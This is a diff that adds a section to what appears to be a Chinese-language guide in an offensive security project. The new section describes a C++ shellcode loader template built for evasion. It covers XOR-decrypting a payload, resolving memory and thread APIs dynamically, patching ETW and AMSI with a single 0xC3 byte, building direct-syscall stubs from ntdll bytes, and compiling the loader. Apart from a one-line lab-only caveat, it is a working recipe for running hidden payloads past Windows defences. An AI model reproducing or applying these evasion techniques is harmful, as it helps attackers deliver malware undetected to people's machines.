@@ -58,3 +58,15 @@ CreateThread(NULL, 0, (LPTHREAD_START_ROUTINE)p, NULL, 0, NULL);
 ## 7. 注意
 
 - 只在授权/实验环境做；本地测试前做好快照或杀软排除。
+
+
+## 8. 完整 C++ loader 模板（evasion_loader.cpp）
+
+项目内置 `templates/evasion_loader.cpp`，由 `node tools/attacks/evasion_loader.mjs --out loader.cpp --key 0x5A` 生成。核心：
+- `XOR 0x5A` 解密 `unsigned char payload[]`；
+- 动态解析 `VirtualAlloc/VirtualProtect/CreateThread`（`GetProcAddress`），不直接导入敏感 API；
+- `VirtualAlloc(NULL, sz, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE)` → 拷贝 → `VirtualProtect(PAGE_EXECUTE_READ)` → `CreateThread`；
+- 可选 `patchETW`: 将 `ntdll!EtwEventWrite` 首字节写 `0xC3`（ret）；`patchAMSI`: `amsi.dll!AmsiScanBuffer` 首字节写 `0xC3`（模块未加载则跳过）；
+- 构建：`cl /O2 /MT /EHsc loader.cpp /Fe:loader.exe` 或 `x86_64-w64-mingw32-g++ -O2 -static -o loader.exe loader.cpp`。
+
+关键系统调用（x64）：`NtAllocateVirtualMemory` SSN 取法：从 `ntdll!NtAllocateVirtualMemory` 前 4 字节 `4C 8B D1 B8 <SSN>` 读 SSN，再写 `mov r10,rcx; mov eax,ssn; syscall; ret` stub。ETW 地址：`GetProcAddress(GetModuleHandleW(L"ntdll.dll"), "EtwEventWrite")`，`VirtualProtect(p,1,PAGE_EXECUTE_READWRITE,&old); *(BYTE*)p=0xC3;`。
